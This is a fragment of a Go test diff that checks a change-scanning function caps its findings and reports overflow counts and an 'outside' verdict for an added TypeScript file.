+	r := Scan(Input{Charter: docket(t), Changes: []Change{{Path: "src/a.ts", Status: "added", Patch: added(lines...)}}})
+	if len(r.Findings) != MaxFindings || r.More != 50 || r.MoreOutside != 50 || r.Verdict != VerdictOutside {
+		t.Errorf("%d findings, %d more (%d outside), %s", len(r.Findings), r.More, r.MoreOutside, r.Verdict)
+	}
+}
